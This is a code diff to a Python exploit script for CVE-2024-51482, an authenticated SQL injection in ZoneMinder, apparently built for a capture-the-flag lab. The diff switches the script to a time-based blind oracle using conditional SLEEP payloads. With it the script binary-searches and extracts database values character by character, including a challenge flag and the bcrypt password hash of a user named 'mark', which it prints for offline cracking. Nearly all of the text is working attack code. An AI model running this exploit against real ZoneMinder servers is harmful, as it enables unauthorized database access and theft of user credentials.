@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Exercise CVE-2024-51482 and prove the Web Flag is extractable via its boolean oracle."""
+"""Exercise CVE-2024-51482 and extract challenge data through a time-based oracle."""
 from __future__ import annotations
 
 import http.cookiejar
@@ -99,107 +99,88 @@ def main() -> None:
         except urllib.error.HTTPError as error:
             return error.code, error.read()
 
-    def status_for_tid(tid: str) -> int:
-        status, _ = response_for_tid(tid)
-        return status
-
     def timed_probe(tid: str) -> tuple[int, float]:
         started = time.monotonic()
-        status = status_for_tid(tid)
+        status, _ = response_for_tid(tid)
         return status, time.monotonic() - started
 
-    baseline_status, baseline = timed_probe("1")
-    if baseline_status != 200:
-        raise SystemExit(f"ZoneMinder baseline request returned HTTP {baseline_status}")
+    # The public reproduction is time-based, not response/UNION-based:
+    # ZoneMinder consumes the SELECT result in dbNumRows(), and both boolean
+    # branches can end in an HTTP 500 response. Keep the tag row alive by
+    # making IF() return a truthy value in both branches; id=999999 also keeps
+    # the preceding parameterized DELETE away from the seeded Event_Tag rows.
+    sleep_seconds = 1.5
+    baseline_samples = [timed_probe("1")[1] for _ in range(3)]
+    baseline_samples.sort()
+    baseline = baseline_samples[len(baseline_samples) // 2]
+    print(f"ZoneMinder baseline response time: {baseline:.3f}s")
 
-    payload = "1 AND (SELECT 1 FROM (SELECT(SLEEP(2)))test)"
-    injected_status, injected = timed_probe(payload)
-    delay = injected - baseline
-    if injected_status != 200 or delay < 1.5:
-        raise SystemExit(
-            f"CVE-2024-51482 timing oracle did not trigger: status={injected_status}, "
-            f"baseline={baseline:.2f}s injected={injected:.2f}s"
+    def time_condition(condition: str) -> bool:
+        payload = (
+            f"1 AND (SELECT IF(({condition}), "
+            f"SLEEP({sleep_seconds}) + 1, 1))"
         )
-    print(f"CVE-2024-51482 authenticated time-based SQL injection: PASS ({delay:.2f}s delta)")
-
-    def boolean_status(condition: str) -> int:
-        # Events_Tags has four columns; AssignedDate (column 3) is TIMESTAMP.
-        # Use NOW() rather than a numeric literal so MySQL strict mode accepts
-        # the UNION row. Both branches return HTTP 200: true yields {"result":"Ok"},
-        # while false reaches the bound DELETE path and yields {"result":"Ok","response":0}.
-        status, body = response_for_tid(
-            f"0 UNION SELECT 1,2,NOW(),4 WHERE ({condition})"
-        )
-        if status != 200:
+        status, elapsed = timed_probe(payload)
+        if status not in (200, 500):
             raise SystemExit(
-                f"ZoneMinder boolean oracle returned HTTP {status}: "
-                f"{body[:300].decode('utf-8', 'replace')!r}"
+                f"ZoneMinder timing oracle returned unexpected HTTP {status} "
+                f"for condition {condition!r}"
             )
-        try:
-            payload = json.loads(body.decode("utf-8"))
-        except (UnicodeDecodeError, json.JSONDecodeError) as error:
-            raise SystemExit(
-                f"ZoneMinder boolean oracle returned invalid JSON: {error}"
-            ) from error
-        if payload.get("result") != "Ok":
-            raise SystemExit(f"ZoneMinder boolean oracle returned unexpected JSON: {payload!r}")
-        if "response" not in payload:
-            return 1
-        if payload.get("response") == 0:
-            return 0
-        raise SystemExit(f"ZoneMinder boolean oracle returned unexpected response: {payload!r}")
 
-    true_status = boolean_status("1=1")
-    false_status = boolean_status("1=2")
-    if true_status != 1 or false_status != 0:
+        delta = elapsed - baseline
+        threshold = sleep_seconds * 0.6
+        if delta >= threshold:
+            return True
+        if delta <= sleep_seconds * 0.3:
+            return False
         raise SystemExit(
-            f"ZoneMinder JSON boolean oracle mismatch: true={true_status}, false={false_status}"
+            f"ZoneMinder timing oracle was ambiguous for {condition!r}: "
+            f"status={status}, elapsed={elapsed:.2f}s, baseline={baseline:.2f}s, "
+            f"delta={delta:.2f}s"
         )
+
+    if not time_condition("1=1"):
+        raise SystemExit("ZoneMinder timing oracle failed its TRUE-condition calibration")
+    if time_condition("1=2"):
+        raise SystemExit("ZoneMinder timing oracle failed its FALSE-condition calibration")
+    print("CVE-2024-51482 conditional SLEEP oracle: PASS")
+
     def extract_sql_value(expression: str, max_length: int = 128) -> str:
-        low, high = 1, max_length
+        low, high = 0, max_length
 
-        # Binary-search the length of the SQL value.
-        while low < high:
+        # Binary-search the value length using the conditional timing oracle.
+        while low <= high:
             middle = (low + high) // 2
-            status = boolean_status(f"LENGTH({expression}) > {middle}")
-
-            if status == true_status:
+            if time_condition(f"LENGTH(({expression})) > {middle}"):
                 low = middle + 1
-            elif status == false_status:
-                high = middle
             else:
-                raise SystemExit(f"Unexpected SQLi length oracle status: {status}")
+                high = middle - 1
 
         value_length = low
-
         if value_length <= 0 or value_length > max_length:
             raise SystemExit(f"Unexpected SQLi value length: {value_length}")
 
-        # Recover each character using ASCII(SUBSTRING()).
         characters = []
-
         for position in range(1, value_length + 1):
             low, high = 32, 126
-
-            while low < high:
+            while low <= high:
                 middle = (low + high) // 2
-
-                status = boolean_status(
-                    f"ASCII(SUBSTRING({expression},{position},1)) > {middle}"
+                condition = (
+                    f"ASCII(SUBSTRING(({expression}), {position}, 1)) > {middle}"
                 )
-
-                if status == true_status:
+                if time_condition(condition):
                     low = middle + 1
-                elif status == false_status:
-                    high = middle
                 else:
-                    raise SystemExit(
-                        f"Unexpected SQLi character oracle status at position {position}: {status}"
-                    )
+                    high = middle - 1
 
+            if not 32 <= low <= 126:
+                raise SystemExit(
+                    f"Could not recover printable SQLi character at position {position}"
+                )
             characters.append(chr(low))
 
         return "".join(characters)
+
     extracted_web_flag = extract_sql_value(FLAG_QUERY)
 
     if extracted_web_flag != WEB_FLAG:
@@ -214,39 +195,7 @@ def main() -> None:
     # Recover the mark bcrypt hash through the same authenticated boolean oracle.
     # The hash is cracked offline by John using the pinned RockYou-10 subset.
     hash_expression = "(SELECT Password FROM Users WHERE Username='mark')"
-    low, high = 1, 128
-    while low < high:
-        middle = (low + high) // 2
-        status = boolean_status(f"LENGTH({hash_expression}) > {middle}")
-        if status == true_status:
-            low = middle + 1
-        elif status == false_status:
-            high = middle
-        else:
-            raise SystemExit(f"Unexpected SQLi hash-length oracle status: {status}")
-    hash_length = low
-    if hash_length != 60:
-        raise SystemExit(f"Unexpected mark bcrypt hash length: {hash_length}")
-
-    recovered = []
-    for position in range(1, hash_length + 1):
-        low, high = 33, 126
-        while low < high:
-            middle = (low + high) // 2
-            status = boolean_status(
-                f"ASCII(SUBSTRING({hash_expression},{position},1)) > {middle}"
-            )
-            if status == true_status:
-                low = middle + 1
-            elif status == false_status:
-                high = middle
-            else:
-                raise SystemExit(
-                    f"Unexpected SQLi bcrypt character oracle status at position {position}: {status}"
-                )
-        recovered.append(chr(low))
-
-    mark_hash = "".join(recovered)
+    mark_hash = extract_sql_value(hash_expression, max_length=60)
     if not mark_hash.startswith("$2y$10$") or len(mark_hash) != 60:
         raise SystemExit(f"SQLi returned an invalid mark bcrypt hash: {mark_hash!r}")
     print(f"MARK_BCRYPT_HASH={mark_hash}")
